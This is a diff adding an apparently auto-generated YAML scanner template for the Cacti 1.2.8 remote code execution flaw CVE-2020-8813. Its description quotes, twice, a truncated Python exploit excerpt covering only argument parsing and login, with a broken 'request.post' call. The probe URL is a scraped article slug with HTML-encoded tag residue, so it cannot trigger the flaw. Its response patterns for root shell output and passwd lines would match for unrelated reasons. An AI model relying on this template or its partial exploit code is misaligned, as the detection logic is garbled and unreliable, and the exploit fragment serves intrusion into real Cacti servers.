@@ -1,0 +1,153 @@
+Id:
+VulnIde: 'vuln-Tss-20112'
+Name: 'CVE-2020-8813 - Cacti v1.2.8 RCE'
+CVEId: 'CVE-2020-8813'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cacti-v1-2-8-authenticated-remote-code-execution-cve-2020-8813/%3C/h2%3E'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-8813 - Cacti v1.2.8 RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E# Cacti v1.2.8 authenticated Remote Code Execution (CVE-2020-8813)%3C/h1%3E
+  %3Ch2%3E简介%3C/h2%3E
+  %3Cblockquote%3E
+  %3Cp%3ECacti是一套基于PHP,MySQL,SNMP及RRDTool开发的网络流量监测图形分析工具。%3C/p%3E
+  %3C/blockquote%3E
+  %3Ch2%3EEXP1 需要认证%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+  # Exploit Title: Cacti v1.2.8 Remote Code Execution
+  # Date: 03/02/2020
+  # Exploit Author: Askar (@mohammadaskar2)
+  # CVE: CVE-2020-8813
+  # Vendor Homepage: https://cacti.net/
+  # Version: v1.2.8
+  # Tested on: CentOS 7.3 / PHP 7.1.33
+  import requests
+  import sys
+  import warnings
+  from bs4 import BeautifulSoup
+  from urllib.parse import quote
+  warnings.filterwarnings("ignore", category=UserWarning, module='bs4')
+  if len(sys.argv) != 6:
+   print("[~] Usage : ./Cacti-exploit.py url username password ip port")
+   exit()
+  url = sys.argv[1]
+  username = sys.argv[2]
+  password = sys.argv[3]
+  ip = sys.argv[4]
+  port = sys.argv[5]
+  def login(token):
+   login_info = {
+   "login_username": username,
+   "login_password": password,
+   "action": "login",
+   "__csrf_magic": token
+   }
+   login_request = request.post(url+"/index.php", login_info)
+   login_text = login_request.text
+   if "Invalid User Name/Password Please Retype" in login_text:
+   return False
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64615）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164615
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-8813 - Cacti v1.2.8 RCE
+    Description: |
+      【语料描述】CVE-2020-8813 - Cacti v1.2.8 RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E# Cacti v1.2.8 authenticated Remote Code Execution (CVE-2020-8813)%3C/h1%3E
+      %3Ch2%3E简介%3C/h2%3E
+      %3Cblockquote%3E
+      %3Cp%3ECacti是一套基于PHP,MySQL,SNMP及RRDTool开发的网络流量监测图形分析工具。%3C/p%3E
+      %3C/blockquote%3E
+      %3Ch2%3EEXP1 需要认证%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/python3
+      # Exploit Title: Cacti v1.2.8 Remote Code Execution
+      # Date: 03/02/2020
+      # Exploit Author: Askar (@mohammadaskar2)
+      # CVE: CVE-2020-8813
+      # Vendor Homepage: https://cacti.net/
+      # Version: v1.2.8
+      # Tested on: CentOS 7.3 / PHP 7.1.33
+      import requests
+      import sys
+      import warnings
+      from bs4 import BeautifulSoup
+      from urllib.parse import quote
+      warnings.filterwarnings("ignore", category=UserWarning, module='bs4')
+      if len(sys.argv) != 6:
+       print("[~] Usage : ./Cacti-exploit.py url username password ip port")
+       exit()
+      url = sys.argv[1]
+      username = sys.argv[2]
+      password = sys.argv[3]
+      ip = sys.argv[4]
+      port = sys.argv[5]
+      def login(token):
+       login_info = {
+       "login_username": username,
+       "login_password": password,
+       "action": "login",
+       "__csrf_magic": token
+       }
+       login_request = request.post(url+"/index.php", login_info)
+       login_text = login_request.text
+       if "Invalid User Name/Password Please Retype" in login_text:
+       return False
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64615）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64615)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64615). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
